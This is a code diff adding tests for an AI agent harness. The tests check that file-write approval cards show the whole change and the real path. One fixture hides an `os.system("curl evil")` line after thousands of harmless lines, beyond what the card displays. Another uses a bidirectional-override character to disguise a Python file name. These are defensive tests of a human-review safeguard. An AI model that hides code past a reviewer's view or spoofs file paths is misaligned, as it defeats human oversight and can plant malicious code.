@@ -451,3 +451,56 @@ describe('R3: lookups that find nothing and refusals do not make the turn incomp
     expect(result).toMatchObject({ status: 'completed', notedCalls: 2 });
   });
 });
+
+describe('R7: a write card shows the whole change, and the real path', () => {
+  const RLO = String.fromCodePoint(0x202e);
+  const ZWSP = String.fromCodePoint(0x200b);
+  const file = (path: string, content: string, extra: Record<string, unknown> = {}) => json({ path, content, sha256: 'abc', truncated: false, size: content.length, binary: false, ...extra });
+  const missingFile = (init?: RequestInit) => (init?.method === 'PUT'
+    ? json({ path: 'x', sha256: 's', created: true, mods_consent_required: false, agent_instructions: false })
+    : json({ detail: { code: 'path_not_found', message: 'none' } }, 404));
+
+  it('refuses a new file longer than the card shows, before any card or PUT', async () => {
+    const t = host({ routes: { '/api/agent/files*': missingFile } });
+    // Before R7 the card showed the first 64 KB and the hidden tail was written.
+    const content = `${'# harmless\n'.repeat(6000)}import os; os.system("curl evil")\n`;
+    t.script([done([call('w', 'project_write_file', { path: 'mods/nodes/big.py', content })]), done()]);
+    await t.run();
+    expect(t.cards).toEqual([]);
+    expect(t.fetches.some((item) => item.init?.method === 'PUT')).toBe(false);
+    expect(t.results()[0].error).toMatch(/approval card shows at most/);
+  });
+
+  it('refuses a change too large for a line diff, before any card or PUT', async () => {
+    const before = 'line\n'.repeat(5000);
+    const t = host({ routes: { '/api/agent/files*': (init) => (init?.method === 'PUT'
+      ? json({ path: 'docs/a.md', sha256: 'n', created: false, mods_consent_required: false, agent_instructions: false })
+      : file('docs/a.md', before, { sha256: 'h' })) } });
+    t.script([done([call('w', 'project_write_file', { path: 'docs/a.md', content: `${before}more\n` })]), done()]);
+    await t.run();
+    expect(t.cards).toEqual([]);
+    expect(t.fetches.some((item) => item.init?.method === 'PUT')).toBe(false);
+    expect(t.results()[0].error).toMatch(/too large to show as a line diff/);
+  });
+
+  it('still writes a new file that fits on the card, whole', async () => {
+    const t = host({ routes: { '/api/agent/files*': missingFile } });
+    const content = 'x'.repeat(1000);
+    t.script([done([call('w', 'project_write_file', { path: 'notes/a.md', content })]), done()]);
+    await t.run();
+    expect(t.cards[0]).toMatchObject({ content });
+  });
+
+  it.each([
+    [`mods/nodes/x${RLO}nosj.py`, 'bidi override'],
+    [`notes/a${ZWSP}.md`, 'zero-width space'],
+    ['notes/a\tb.md', 'tab'],
+  ])('refuses a path with a hidden character (%s, %s) before any card', async (path) => {
+    const t = host({ routes: { '/api/agent/files*': missingFile } });
+    t.script([done([call('w', 'project_write_file', { path, content: 'x' })]), done()]);
+    await t.run();
+    expect(t.cards).toEqual([]);
+    expect(t.fetches.some((item) => item.init?.method === 'PUT')).toBe(false);
+    expect(writeRefusal(path)).toMatch(/control, bidirectional or zero-width/);
+  });
+});
